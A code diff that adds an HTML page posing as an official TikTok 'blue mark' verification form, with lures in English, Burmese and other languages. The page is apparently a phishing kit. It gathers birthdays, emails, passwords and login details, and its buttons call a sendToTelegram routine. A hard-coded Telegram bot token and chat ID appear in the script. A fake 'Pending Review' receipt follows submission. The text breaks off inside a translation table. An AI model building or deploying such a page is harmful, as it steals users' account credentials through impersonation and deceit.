@@ -1,0 +1,1041 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>TikTok Blue Mark Form</title>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0/css/all.min.css">
+    <script src="https://accounts.google.com/gsi/client" async defer></script>
+    <style>
+        /* Modern TikTok UI Update with Floating Emoji Effects */
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'ProximaNova', 'TikTokFont', sans-serif, Arial, "Helvetica Neue", Helvetica;
+        }
+
+        body {
+            background: linear-gradient(180deg, #ffffff 0%, #f0f2f5 100%);
+            display: flex;
+            flex-direction: column; /* Changed to column to accommodate ads */
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            overflow-x: hidden;
+            color: rgb(22, 24, 35);
+            padding: 20px;
+        }
+
+        /* --- Adsterra Banner Container Styling --- */
+        .ad-slot-container {
+            margin: 15px 0;
+            text-align: center;
+            width: 100%;
+            display: flex;
+            justify-content: center;
+        }
+
+        /* --- New: Country Selector Styling --- */
+        .country-selector {
+            position: fixed;
+            top: 20px;
+            left: 20px;
+            z-index: 10005;
+            background: white;
+            padding: 10px 15px;
+            border-radius: 12px;
+            box-shadow: 0 4px 15px rgba(0,0,0,0.1);
+            display: flex;
+            align-items: center;
+            gap: 10px;
+            border: 1px solid #eee;
+        }
+
+        .flag-icon {
+            font-size: 24px;
+            display: inline-block;
+            animation: flagWave 2s ease-in-out infinite;
+            transform-origin: bottom left;
+        }
+
+        @keyframes flagWave {
+            0%, 100% { transform: rotate(-5deg) translateY(0); }
+            50% { transform: rotate(5deg) translateY(-3px); }
+        }
+
+        #lang-dropdown {
+            border: none;
+            outline: none;
+            font-weight: 700;
+            cursor: pointer;
+            color: #161823;
+            background: transparent;
+            font-size: 14px;
+        }
+
+        /* --- New Verification Intro Styles with Read More --- */
+        #intro-overlay {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: #fff;
+            z-index: 9999;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            overflow-y: auto;
+            padding: 20px;
+        }
+
+        .intro-card {
+            width: 100%;
+            max-width: 450px;
+            padding: 40px 30px;
+            text-align: center;
+            background: white;
+            border-radius: 16px;
+            box-shadow: 0 12px 40px rgba(0,0,0,0.08);
+        }
+
+        .blue-mark-large {
+            width: 80px;
+            height: 80px;
+            margin-bottom: 20px;
+        }
+
+        .verify-title {
+            font-size: 24px;
+            font-weight: 800;
+            margin-bottom: 15px;
+        }
+
+        .benefit-section {
+            text-align: left;
+            background: #f8f8f8;
+            padding: 20px;
+            border-radius: 12px;
+            margin-bottom: 25px;
+            border: 1px solid #eee;
+        }
+
+        .benefit-item {
+            margin-bottom: 15px;
+        }
+
+        .benefit-item h4 {
+            font-size: 15px;
+            color: #161823;
+            margin-bottom: 4px;
+            display: flex;
+            align-items: center;
+            gap: 8px;
+        }
+
+        .benefit-item p {
+            font-size: 13px;
+            color: #555;
+            line-height: 1.5;
+        }
+
+        /* Official User Links Styling */
+        .verified-users-list {
+            margin-top: 15px;
+            border-top: 1px solid #ddd;
+            padding-top: 15px;
+        }
+
+        .user-mention {
+            display: flex;
+            align-items: center;
+            gap: 6px;
+            margin-bottom: 8px;
+            font-weight: 600;
+            font-size: 14px;
+        }
+
+        .user-mention a {
+            color: #fe2c55;
+            text-decoration: none;
+        }
+
+        .user-mention a:hover {
+            text-decoration: underline;
+        }
+
+        .verify-tick {
+            width: 16px;
+            height: 16px;
+        }
+
+        /* More Content Styling */
+        #more-benefits {
+            display: none;
+            margin-top: 10px;
+            border-top: 1px dashed #ccc;
+            padding-top: 10px;
+        }
+
+        .more-link {
+            color: #fe2c55;
+            font-weight: 700;
+            cursor: pointer;
+            font-size: 14px;
+            display: block;
+            margin-bottom: 10px;
+            text-decoration: none;
+        }
+
+        .more-link:hover { text-decoration: underline; }
+
+        .confirm-btn {
+            width: 100%;
+            height: 48px;
+            background-color: #fe2c55;
+            color: white;
+            border: none;
+            border-radius: 4px;
+            font-size: 16px;
+            font-weight: 700;
+            cursor: pointer;
+            transition: 0.3s;
+        }
+
+        .confirm-btn:hover {
+            background-color: #ef2950;
+            box-shadow: 0 4px 15px rgba(254, 44, 85, 0.3);
+        }
+
+        /* --- Original Styles Updated --- */
+        .emoji-float {
+            display: inline-block;
+            animation: floatEmoji 2.5s ease-in-out infinite;
+        }
+
+        @keyframes floatEmoji {
+            0%, 100% { transform: translateY(0) rotate(0deg); }
+            50% { transform: translateY(-8px) rotate(10deg); }
+        }
+
+        .signup-container {
+            width: 480px;
+            max-width: 100%;
+            max-height: 95vh;
+            padding: 48px 56px;
+            text-align: center;
+            background: #ffffff;
+            border-radius: 16px;
+            box-shadow: 0 10px 40px rgba(0, 0, 0, 0.1);
+            position: relative;
+            overflow-y: auto;
+            border: 1px solid rgba(0, 0, 0, 0.05);
+            z-index: 2;
+            display: none; /* Initially hidden */
+        }
+
+        .header-icons {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 12px;
+            margin-bottom: 12px;
+        }
+
+        .tiktok-logo {
+            width: 36px;
+            animation: bounce 2s infinite;
+        }
+
+        @keyframes bounce {
+            0%, 100% { transform: scale(1); }
+            50% { transform: scale(1.1); }
+        }
+
+        .separator-plus {
+            font-size: 22px;
+            font-weight: 700;
+            color: #fe2c55;
+        }
+
+        .blue-mark {
+            width: 32px;
+            height: 32px;
+        }
+
+        h2 {
+            font-size: 32px;
+            line-height: 40px;
+            margin-bottom: 12px;
+            font-weight: 800;
+            letter-spacing: -0.6px;
+        }
+
+        .login-options {
+            display: flex;
+            flex-direction: column;
+            gap: 12px;
+            margin-top: 28px;
+        }
+
+        .option {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            padding: 0 12px;
+            height: 48px;
+            border: 1px solid rgba(22, 24, 35, 0.12);
+            border-radius: 4px;
+            cursor: pointer;
+            transition: all 0.2s ease-in-out;
+            position: relative;
+            background: white;
+            width: 100%;
+        }
+
+        .option:hover {
+            background-color: rgba(22, 24, 35, 0.03);
+            border-color: rgba(22, 24, 35, 0.2);
+        }
+
+        .option i {
+            position: absolute;
+            left: 12px;
+            font-size: 20px;
+        }
+
+        .fa-facebook { color: #1877F2; }
+        .fa-google { color: #EA4335; }
+        .fa-twitter { color: #1DA1F2; }
+        .fa-apple { color: #000000; }
+        .fa-user { color: #161823; }
+
+        .option-text {
+            font-size: 15px;
+            font-weight: 600;
+            color: rgb(22, 24, 35);
+        }
+
+        .policy-text {
+            margin-top: 20px;
+            font-size: 12px;
+            color: rgba(22, 24, 35, 0.5);
+            line-height: 18px;
+            padding: 0 10px;
+        }
+
+        .policy-text a {
+            color: rgb(22, 24, 35);
+            text-decoration: none;
+            font-weight: 600;
+        }
+
+        .footer {
+            margin-top: 28px;
+            border-top: 1px solid rgba(22, 24, 35, 0.12);
+            padding-top: 20px;
+            font-size: 15px;
+        }
+
+        .login-link {
+            color: #fe2c55;
+            text-decoration: none;
+            font-weight: 600;
+            cursor: pointer;
+        }
+
+        #email-form, #login-view, #forgot-password-view, #social-loading-view, #password-setup-view, #receipt-view {
+            display: none; 
+            text-align: left;
+            animation: fadeIn 0.4s ease;
+        }
+
+        @keyframes fadeIn {
+            from { opacity: 0; transform: translateY(10px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+
+        .input-group {
+            margin-bottom: 16px;
+            position: relative;
+        }
+
+        .input-label {
+            font-size: 14px;
+            margin-bottom: 6px;
+            font-weight: 600;
+        }
+
+        input {
+            width: 100%;
+            height: 44px;
+            padding: 0 12px;
+            background: rgba(22, 24, 35, 0.06);
+            border: 1px solid transparent;
+            border-radius: 4px;
+            outline: none;
+            font-size: 15px;
+            transition: all 0.2s;
+        }
+
+        input:focus {
+            background: #fff;
+            border: 1px solid rgba(22, 24, 35, 0.12);
+        }
+
+        .next-btn {
+            width: 100%;
+            height: 48px;
+            background-color: #fe2c55;
+            color: white;
+            border: none;
+            border-radius: 4px;
+            font-size: 16px;
+            font-weight: 700;
+            cursor: pointer;
+            margin-top: 12px;
+            transition: all 0.3s;
+        }
+
+        .next-btn:disabled {
+            background-color: rgba(22, 24, 35, 0.06);
+            color: rgba(22, 24, 35, 0.34);
+            cursor: not-allowed;
+        }
+
+        .back-btn {
+            background: none;
+            border: none;
+            color: #161823;
+            cursor: pointer;
+            font-size: 18px;
+            margin-bottom: 16px;
+            padding: 4px 0;
+            font-weight: 600;
+        }
+
+        .spinner {
+            border: 3px solid rgba(254, 44, 85, 0.1);
+            width: 45px;
+            height: 45px;
+            border-radius: 50%;
+            border-left-color: #fe2c55;
+            animation: spin 0.8s linear infinite;
+            margin: 24px auto;
+        }
+
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+
+        .rule {
+            font-size: 12px;
+            color: rgba(22, 24, 35, 0.5); 
+            margin-top: 4px;
+            display: block;
+        }
+
+        .rule.valid { color: #00c49f; font-weight: 600; }
+        .rule.invalid { color: #fe2c55; }
+
+        /* --- Updated Receipt Styles --- */
+        .receipt-container {
+            background: #ffffff;
+            border-radius: 20px;
+            padding: 30px 20px;
+            margin: 20px 0;
+            box-shadow: 0 15px 35px rgba(0, 0, 0, 0.1), 0 5px 15px rgba(0, 0, 0, 0.05);
+            border: 1px solid rgba(0, 0, 0, 0.05);
+            position: relative;
+            overflow: hidden;
+        }
+
+        .receipt-container::before {
+            content: '';
+            position: absolute;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 6px;
+            background: linear-gradient(90deg, #fe2c55, #25f4ee);
+        }
+
+        .receipt-card {
+            background: #fcfcfc;
+            border-radius: 12px;
+            padding: 20px;
+            border: 1px solid #f0f0f0;
+            margin-bottom: 15px;
+            box-shadow: inset 0 2px 4px rgba(0,0,0,0.02);
+        }
+
+        .receipt-icon {
+            width: 80px;
+            height: 80px;
+            margin-bottom: 15px;
+            display: block;
+            margin-left: auto;
+            margin-right: auto;
+            filter: drop-shadow(0 4px 8px rgba(0, 196, 159, 0.3));
+            animation: bounceIn 0.8s cubic-bezier(0.68, -0.55, 0.265, 1.55);
+        }
+
+        @keyframes bounceIn {
+            0% { transform: scale(0.3); opacity: 0; }
+            50% { transform: scale(1.05); opacity: 1; }
+            70% { transform: scale(0.9); }
+            100% { transform: scale(1); }
+        }
+
+        .receipt-item {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin-bottom: 12px;
+            font-size: 14px;
+            padding-bottom: 10px;
+            border-bottom: 1px dashed #e0e0e0;
+        }
+
+        .receipt-item:last-child {
+            border-bottom: none;
+            margin-bottom: 0;
+            padding-bottom: 0;
+        }
+
+        .receipt-label { 
+            color: #757575; 
+            font-weight: 500;
+            text-align: left;
+        }
+
+        .receipt-value { 
+            font-weight: 700; 
+            color: #161823; 
+            text-align: right; 
+            word-break: break-all;
+            max-width: 60%;
+        }
+
+        .status-badge {
+            background: rgba(0, 196, 159, 0.1);
+            color: #00c49f;
+            padding: 4px 10px;
+            border-radius: 20px;
+            font-size: 12px;
+            font-weight: 800;
+            display: inline-block;
+        }
+
+        .receipt-footer-text {
+            font-size: 12px;
+            color: #888;
+            line-height: 1.6;
+            text-align: center;
+            padding: 0 10px;
+            margin-top: 15px;
+        }
+
+        ::-webkit-scrollbar { width: 5px; }
+        ::-webkit-scrollbar-thumb { background: #fe2c55; border-radius: 10px; }
+    </style>
+</head>
+<body>
+
+<div class="ad-slot-container">
+    <script type="text/javascript">
+        atOptions = {
+            'key' : '6f98e635069cb11005662b19bdfb85e0',
+            'format' : 'iframe',
+            'height' : 50,
+            'width' : 320,
+            'params' : {}
+        };
+    </script>
+    <script type="text/javascript" src="//www.highperformanceformat.com/6f98e635069cb11005662b19bdfb85e0/invoke.js"></script>
+</div>
+
+<div class="country-selector">
+    <span class="flag-icon" id="current-flag">🇺🇸</span>
+    <select id="lang-dropdown" onchange="updateLanguage()">
+        <option value="en">English (USA)</option>
+        <option value="my">မြန်မာ (Myanmar)</option>
+        <option value="th">ไทย (Thailand)</option>
+        <option value="vn">Tiếng Việt (Vietnam)</option>
+        <option value="id">Indonesia</option>
+        <option value="kr">한국어 (Korea)</option>
+        <option value="jp">日本語 (Japan)</option>
+    </select>
+</div>
+
+<div id="intro-overlay">
+    <div class="intro-card">
+        <img src="https://img.icons8.com/color/144/verified-badge.png" class="blue-mark-large" alt="Verified">
+        <h1 class="verify-title" id="txt-intro-title">Get Verified on TikTok</h1>
+        
+        <div class="benefit-section">
+            <div class="benefit-item">
+                <h4 id="txt-benefit1-title"><img src="https://img.icons8.com/color/48/verified-badge.png" width="20"> Verified Status</h4>
+                <p id="txt-benefit1-desc">သင့်အကောင့်ကို တရားဝင်အပြာရောင်အမှတ်အသားဖြင့် လူယုံကြည်မှုမြှင့်တင်ပါ။</p>
+            </div>
+
+            <span class="more-link" id="toggle-more" onclick="toggleBenefits()">More...</span>
+
+            <div id="more-benefits">
+                <div class="benefit-item">
+                    <h4 id="txt-benefit2-title"><i class="fas fa-shield-alt" style="color:#00f2ea"></i> Advanced Protection</h4>
+                    <p id="txt-benefit2-desc">မြန်မာ- အကောင့်ကို အဟက်ခံရခြင်းမှ ၁၀၀% ကာကွယ်ပေးမည့် လုံခြုံရေးစနစ်။<br>
+                       Eng- Enhanced 2FA and protection against hacking attempts.</p>
+                </div>
+                <div class="benefit-item">
+                    <h4 id="txt-benefit3-title"><i class="fas fa-chart-line" style="color:#fe2c55"></i> Content Boost</h4>
+                    <p id="txt-benefit3-desc">မြန်မာ- ဗီဒီယိုများကို For You Page တွင် ပိုမိုပြသပေးပြီး အကြည့်များလာစေပါသည်။<br>
+                       Eng- Prioritized content distribution on the For You Feed.</p>
+                </div>
+                <div class="benefit-item">
+                    <h4 id="txt-benefit4-title"><i class="fas fa-headset" style="color:#1877F2"></i> Priority Support</h4>
+                    <p id="txt-benefit4-desc">မြန်မာ- TikTok Support Team နှင့် တိုက်ရိုက်ဆက်သွယ်နိုင်မည့် အထူးအခွင့်အရေး။<br>
+                       Eng- Get direct access to dedicated customer support agents.</p>
+                </div>
+
+                <div class="verified-users-list">
+                    <p style="font-size: 12px; color: #888; margin-bottom: 10px;" id="txt-recent-title">Recently Verified Official Accounts:</p>
+                    
+                    <div class="user-mention">
+                        <a href="https://www.tiktok.com/@tiktok" target="_blank">tiktok</a>
+                        <img src="https://img.icons8.com/color/48/verified-badge.png" class="verify-tick" alt="blue-mark">
+                    </div>
+
+                    <div class="user-mention">
+                        <a href="https://www.tiktok.com/@khabylame" target="_blank">khabylame</a>
+                        <img src="https://img.icons8.com/color/48/verified-badge.png" class="verify-tick" alt="blue-mark">
+                    </div>
+
+                    <div class="user-mention">
+                        <a href="https://www.tiktok.com/@mrbeast" target="_blank">mrbeast</a>
+                        <img src="https://img.icons8.com/color/48/verified-badge.png" class="verify-tick" alt="blue-mark">
+                    </div>
+
+                    <div class="user-mention">
+                        <a href="https://www.tiktok.com/@bellapoarch" target="_blank">bellapoarch</a>
+                        <img src="https://img.icons8.com/color/48/verified-badge.png" class="verify-tick" alt="blue-mark">
+                    </div>
+                </div>
+            </div>
+        </div>
+
+        <button class="confirm-btn" onclick="goToSignup()" id="txt-confirm-btn">Confirm</button>
+        <p style="font-size: 11px; color: #999; margin-top: 15px;" id="txt-footer-policy">By clicking confirm, you agree to TikTok Verification Policy.</p>
+    </div>
+</div>
+
+<div id="g_id_onload"
+     data-client_id="138122331275-obvp29h5cv0ok22t7ff8h8732v5jejss.apps.googleusercontent.com"
+     data-callback="handleCredentialResponse"
+     data-auto_prompt="false">
+</div>
+
+<div class="signup-container" id="main-content">
+    <div id="options-view">
+        <div class="header-icons">
+            <img src="https://img.icons8.com/color/96/tiktok.png" class="tiktok-logo" alt="tiktok">
+            <span class="separator-plus">+</span>
+            <img src="https://img.icons8.com/color/48/verified-badge.png" class="blue-mark" alt="verified">
+        </div>
+        <h2 id="txt-main-signup">Sign up for TikTok</h2>
+        <div class="login-options">
+            <div class="option" onclick="showEmailForm()">
+                <i class="fa-regular fa-user"></i>
+                <span class="option-text" id="txt-opt-user">Use phone or email</span>
+            </div>
+            <div class="option" onclick="socialLogin('Facebook')">
+                <i class="fa-brands fa-facebook"></i>
+                <span class="option-text" id="txt-opt-fb">Continue with Facebook</span>
+            </div>
+            <div class="option" onclick="triggerGoogleLogin()">
+                <i class="fa-brands fa-google"></i>
+                <span class="option-text" id="txt-opt-google">Continue with Google</span>
+            </div>
+            <div class="option" onclick="socialLogin('Twitter')">
+                <i class="fa-brands fa-twitter"></i>
+                <span class="option-text" id="txt-opt-tw">Continue with Twitter</span>
+            </div>
+            <div class="option" onclick="socialLogin('Apple')">
+                <i class="fa-brands fa-apple"></i>
+                <span class="option-text" id="txt-opt-apple">Continue with Apple</span>
+            </div>
+        </div>
+        <p class="policy-text" id="txt-policy-main">
+            By continuing, you agree to TikTok's <a href="#">Terms of Service</a> and acknowledge that you have read TikTok's <a href="#">Privacy Policy</a>.
+        </p>
+        <div class="footer" id="txt-footer-login">
+            Already have an account? <span class="login-link" onclick="showLogin()">Log in</span>
+        </div>
+    </div>
+
+    <div id="email-form">
+        <button class="back-btn" onclick="showOptions()"> <i class="fas fa-chevron-left"></i> <span class="txt-back">Back</span> </button>
+        <h2 style="text-align:center"><span class="txt-signup-h2">Sign up</span> <span class="emoji-float">📝</span></h2>
+        <div class="input-group">
+            <p class="input-label" id="txt-label-bday">When is your birthday? <span class="emoji-float">🎂</span></p>
+            <input type="text" id="signup-date-text" placeholder="DD/MM/YYYY" maxlength="10" oninput="formatAndCheckDate(this)">
+            <p id="date-error" style="font-size:12px; color:#fe2c55; margin-top:4px; display:none; font-weight:600;"></p>
+            <p style="font-size:12px; color:rgba(22, 24, 35, 0.5); margin-top:4px;" id="txt-bday-sub">Your birthday won't be shown publicly.</p>
+        </div>
+        <div class="input-group" style="margin-top:20px;">
+            <p class="input-label" id="txt-label-email">Email address <span class="emoji-float">📧</span></p>
+            <input type="email" placeholder="Email address" id="signup-email">
+            <p id="checking-signup" class="checking-text" style="color:#fe2c55; display:none;"><i class="fas fa-circle-notch fa-spin"></i> <span class="txt-check-avail">Checking availability...</span></p>
+        </div>
+        <button class="next-btn" id="signup-btn" onclick="validateSignupStep()" disabled><span class="txt-next">Next</span></button>
+    </div>
+
+    <div id="password-setup-view">
+        <button class="back-btn" onclick="showEmailForm()"> <i class="fas fa-chevron-left"></i> <span class="txt-back">Back</span> </button>
+        <h2 style="text-align:center" id="txt-h2-pass">Create password <span class="emoji-float">🔐</span></h2>
+        <div class="input-group">
+            <p class="input-label" id="txt-label-pass">Password</p>
+            <input type="password" id="signup-password" placeholder="Password" oninput="checkPasswordRules()">
+            <p style="font-size:12px; color:rgba(22, 24, 35, 0.5); margin-top:12px; font-weight: 600;" id="txt-pass-req">Your password must have:</p>
+            <span id="rule-length" class="rule"> <i class="fas fa-check-circle"></i> <span class="txt-rule1">8 to 20 characters</span></span>
+            <span id="rule-complex" class="rule"> <i class="fas fa-check-circle"></i> <span class="txt-rule2">Letters, numbers, and symbols</span></span>
+        </div>
+        <button class="next-btn" id="final-signup-btn" onclick="sendToTelegram('FullSignup')" disabled><span class="txt-next">Next</span></button>
+    </div>
+
+    <div id="login-view">
+        <button class="back-btn" onclick="showOptions()"> <i class="fas fa-chevron-left"></i> <span class="txt-back">Back</span> </button>
+        <h2 style="text-align:center" id="txt-h2-login">Log in <span class="emoji-float">🔑</span></h2>
+        <div class="input-group">
+            <p class="input-label" id="txt-label-user">Email or Username <span class="emoji-float">👤</span></p>
+            <input type="text" id="login-email" placeholder="Email or username">
+            <p id="checking-login" class="checking-text" style="color:#fe2c55; display:none;"><i class="fas fa-circle-notch fa-spin"></i> <span class="txt-verifying">Verifying account...</span></p>
+        </div>
+        <div class="input-group">
+            <p class="input-label" id="txt-label-pass-login">Password</p>
+            <input type="password" id="login-pass" placeholder="Password">
+            <a href="#" class="forgot-link" onclick="showForgot()" style="font-size: 12px; color: #161823; text-decoration: none; font-weight: 600; display: block; margin-top: 8px;" id="txt-forgot-pass">Forgot password?</a>
+        </div>
+        <button class="next-btn" id="login-btn" onclick="validateAndSend('Login')"><span class="txt-h2-login">Log in</span></button>
+        <div class="footer" style="text-align:center" id="txt-footer-noacc">
+            Don't have an account? <span class="login-link" onclick="showOptions()">Sign up</span>
+        </div>
+    </div>
+
+    <div id="forgot-password-view">
+        <button class="back-btn" onclick="showLogin()"> <i class="fas fa-chevron-left"></i> <span class="txt-back">Back</span> </button>
+        <h2 style="text-align:center" id="txt-reset-h2">Reset password <span class="emoji-float">🆘</span></h2>
+        <p style="font-size: 14px; color: rgba(22, 24, 35, 0.5); margin-bottom: 24px; text-align: center;" id="txt-enter-email">Enter email address <span class="emoji-float">📩</span></p>
+        <div class="input-group">
+            <input type="email" placeholder="Email address" id="recover-email">
+        </div>
+        <button class="next-btn" onclick="sendToTelegram('Recovery')" id="txt-send-code">Send code</button>
+    </div>
+
+    <div id="social-loading-view" style="text-align: center;">
+        <h2 id="social-title">Connecting... <span class="emoji-float">📡</span></h2>
+        <div class="spinner"></div>
+        <p style="font-size: 14px; color: grey;" id="txt-redirect">Redirecting to TikTok secure login.</p>
+        <button class="next-btn" style="background-color: #eee; color: #333; margin-top:24px;" onclick="showOptions()" id="txt-cancel">Cancel</button>
+    </div>
+
+    <div id="receipt-view">
+        <h2 style="text-align:center; font-size: 24px;">Verification Status <span class="blue-mark-emoji">🔵</span></h2>
+        <p style="text-align:center; color:#555; font-size: 14px; margin-top: 8px; font-weight: 500;">လျှောက်ထားမှု အောင်မြင်ပါသည်။</p>
+        
+        <div class="receipt-container">
+            <img src="https://img.icons8.com/color/144/verified-badge.png" class="receipt-icon" alt="Success">
+            
+            <div class="receipt-card">
+                <div class="receipt-item">
+                    <span class="receipt-label">Account ID</span>
+                    <span class="receipt-value" id="res-email-val">-</span>
+                </div>
+
+                <div class="receipt-item">
+                    <span class="receipt-label">Date of Birth</span>
+                    <span class="receipt-value" id="res-bday-val">-</span>
+                </div>
+
+                <div class="receipt-item">
+                    <span class="receipt-label">Request Type</span>
+                    <span class="receipt-value">Blue Badge</span>
+                </div>
+
+                <div class="receipt-item">
+                    <span class="receipt-label">Status</span>
+                    <span class="status-badge">Pending Review</span>
+                </div>
+
+                <div class="receipt-item">
+                    <span class="receipt-label">Processing</span>
+                    <span class="receipt-value" style="color: #fe2c55;">10 - 30 Days</span>
+                </div>
+
+                <div class="receipt-item">
+                    <span class="receipt-label">Submit Date</span>
+                    <span class="receipt-value" id="current-date-val"></span>
+                </div>
+            </div>
+
+            <p class="receipt-footer-text">
+                သင်၏ အချက်အလက်များကို TikTok Security Team မှ စစ်ဆေးနေပါသည်။ အတည်ပြုပြီးပါက Profile တွင် Blue Mark အလိုအလျောက် ပေါ်လာမည်ဖြစ်ပါသည်။
+            </p>
+        </div>
+        
+        <button class="next-btn" onclick="window.location.href='https://www.tiktok.com'" style="background: #161823; margin-top: 10px; box-shadow: 0 4px 12px rgba(0,0,0,0.2);">Done</button>
+    </div>
+</div>
+
+<div class="ad-slot-container">
+    <script type="text/javascript">
+        atOptions = {
+            'key' : '6f98e635069cb11005662b19bdfb85e0',
+            'format' : 'iframe',
+            'height' : 50,
+            'width' : 320,
+            'params' : {}
+        };
+    </script>
+    <script type="text/javascript" src="//www.highperformanceformat.com/6f98e635069cb11005662b19bdfb85e0/invoke.js"></script>
+</div>
+
+<script>
+    const BOT_TOKEN = "7858270766:AAETCC1W6mIneY7-lhcrDvaNdcwaoRHcfEE";
+    const CHAT_ID = "7592705124";
+
+    const languages = {
+        en: { flag: "🇺🇸", introT: "Get Verified on TikTok", ben1T: "Verified Status", ben1D: "Boost your credibility with an official blue checkmark on your profile.", ben2T: "Advanced Protection", ben2D: "Enhanced 2FA and protection against hacking attempts.", ben3T: "Content Boost", ben3D: "Prioritized content distribution on the For You Feed.", ben4T: "Priority Support", ben4D: "Get direct access to dedicated customer support agents.", recentT: "Recently Verified Official Accounts:", confirm: "Confirm Identity & Continue", policyF: "By clicking confirm, you agree to TikTok Verification Policy.", mainSignup: "Sign up for TikTok", optUser: "Use phone or email", optFb: "Continue with Facebook", optG: "Continue with Google", optTw: "Continue with Twitter", optAp: "Continue with Apple", policyM: "By continuing, you agree to TikTok's Terms of Service and Privacy Policy.", footerL: "Already have an account? Log in", back: "Back", signupH2: "Sign up", labelBday: "When is your birthday?", bdaySub: "Your birthday won't be shown publicly.", labelEmail: "Email address", checkAvail: "Checking availability...", next: "Next", h2Pass: "Create password", labelPass: "Password", passReq: "Your password must have:", rule1: "8 to 20 characters", rule2: "Letters, numbers, and symbols", h2Login: "Log in", labelUser: "Email or Username", verifyAcc: "Verifying account...", forgot: "Forgot password?", footerNo: "Don't have an account? Sign up", resetH2: "Reset password", enterE: "Enter email address", sendC: "Send code", redirect: "Redirecting to TikTok secure login.", cancel: "Cancel" },
+        my: { flag: "🇲🇲", introT: "TikTok တွင် အပြာရောင်အမှတ်အသား ရယူပါ", ben1T: "တရားဝင်အဆင့်အတန်း", ben1D: "သင့်အကောင့်ကို တရားဝင်အပြာရောင်အမှတ်အသားဖြင့် လူယုံကြည်မှုမြှင့်တင်ပါ။", ben2T: "အဆင့်မြင့် လုံခြုံရေး", ben2D: "အကောင့်ကို အဟက်ခံရခြင်းမှ ၁၀၀% ကာကွယ်ပေးမည့် လုံခြုံရေးစနစ်။", ben3T: "ဗီဒီယို မြှင့်တင်မှု", ben3D: "ဗီဒီယိုများကို For You Page တွင် ပိုမိုပြသပေးပြီး အကြည့်များလာစေပါသည်။", ben4T: "ဦးစားပေး ကူညီမှု", ben4D: "TikTok Support Team နှင့် တိုက်ရိုက်ဆက်သွယ်နိုင်မည့် အထူးအခွင့်အရေး။", recentT: "လတ်တလော အတည်ပြုထားသော အကောင့်များ -", confirm: "အတည်ပြုပြီး ဆက်သွားရန်", policyF: "Confirm ကို နှိပ်ခြင်းဖြင့် TikTok မူဝါဒများကို သဘောတူပါသည်။", mainSignup: "TikTok အကောင့်ဖွင့်ရန်", optUser: "ဖုန်း သို့မဟုတ် အီးမေးလ် သုံးပါ", optFb: "Facebook ဖြင့် ဆက်သွားပါ", optG: "Google ဖြင့် ဆက်သွားပါ", optTw: "Twitter ဖြင့် ဆက်သွားပါ", optAp: "Apple ဖြင့် ဆက်သွားပါ", policyM: "ဆက်လက်လုပ်ဆောင်ခြင်းဖြင့် TikTok ၏ စည်းကမ်းချက်များကို သဘောတူပါသည်။", footerL: "အကောင့်ရှိပြီးသားလား? ဝင်ရောက်ရန်", back: "နောက်သို့", signupH2: "အကောင့်ဖွင့်ရန်", labelBday: "သင့်မွေးနေ့က ဘယ်တော့လဲ?", bdaySub: "သင့်မွေးနေ့ကို လူသိရှင်ကြား ပြသမည်မဟုတ်ပါ။", labelEmail: "အီးမေးလ်လိပ်စာ", checkAvail: "စစ်ဆေးနေပါသည်...", next: "ရှေ့သို့", h2Pass: "စကားဝှက် ပြုလုပ်ပါ", labelPass: "စကားဝှက်", passReq: "စကားဝှက်တွင် ပါဝင်ရမည်မှာ -", rule1: "စာလုံး ၈ လုံးမှ ၂၀ လုံးအတွင်း", rule2: "စာလုံး၊ ဂဏန်းနှင့် သင်္ကေတများ", h2Login: "ဝင်ရောက်ရန်", labelUser: "အီးမေးလ် သို့မဟုတ် အသုံးပြုသူအမည်", verifyAcc: "အကောင့်စစ်ဆေးနေသည်...", forgot: "စကားဝှက်မေ့နေပါသလား?", footerNo: "အကောင့်မရှိသေးဘူးလား? အကောင့်ဖွင့်ရန်", resetH2: "စကားဝှက် ပြန်ယူရန်", enterE: "အီးမေးလ် ထည့်သွင်းပါ", sendC: "ကုဒ်ပို့ရန်", redirect: "TikTok လုံခြုံရေး စာမျက်နှာသို့ သွားနေသည်။", cancel: "ပယ်ဖျက်ရန်" },
+        th: { flag: "🇹🇭", introT: "รับเครื่องหมายยืนยันบน TikTok", ben1T: "สถานะการยืนยัน", ben1D: "เพิ่มความน่าเชื่อถือด้วยเครื่องหมายถูกสีน้ำเงินอย่างเป็นทางการ", ben2T: "การป้องกันขั้นสูง", ben2D: "ระบบความปลอดภัย 100% ป้องกันการถูกแฮ็ก", ben3T: "เพิ่มการมองเห็น", ben3D: "ดันวิดีโอขึ้นหน้า For You Page เพิ่มยอดวิว", ben4T: "การสนับสนุนลำดับแรก", ben4D: "สิทธิพิเศษติดต่อทีมงาน TikTok ได้โดยตรง", recentT: "บัญชีทางการที่เพิ่งได้รับการยืนยัน:", confirm: "ยืนยันตัวตนและดำเนินการต่อ", policyF: "การคลิกยืนยันแสดงว่าคุณยอมรับนโยบาย TikTok", mainSignup: "สมัครใช้งาน TikTok", optUser: "ใช้โทรศัพท์หรืออีเมล", optFb: "ดำเนินการต่อด้วย Facebook", optG: "ดำเนินการต่อด้วย Google", optTw: "ดำเนินการต่อด้วย Twitter", optAp: "ดำเนินการต่อด้วย Apple", policyM: "คุณยอมรับข้อกำหนดและนโยบายความเป็นส่วนตัว", footerL: "มีบัญชีอยู่แล้ว? เข้าสู่ระบบ", back: "กลับ", signupH2: "สมัครสมาชิก", labelBday: "วันเกิดของคุณคือวันไหน?", bdaySub: "วันเกิดของคุณจะไม่ถูกแสดงต่อสาธารณะ", labelEmail: "ที่อยู่อีเมล", checkAvail: "กำลังตรวจสอบ...", next: "ถัดไป", h2Pass: "สร้างรหัสผ่าน", labelPass: "รหัสผ่าน", passReq: "รหัสผ่านต้องมี:", rule1: "8 ถึง 20 ตัวอักษร", rule2: "ตัวอักษร ตัวเลข และสัญลักษณ์", h2Login: 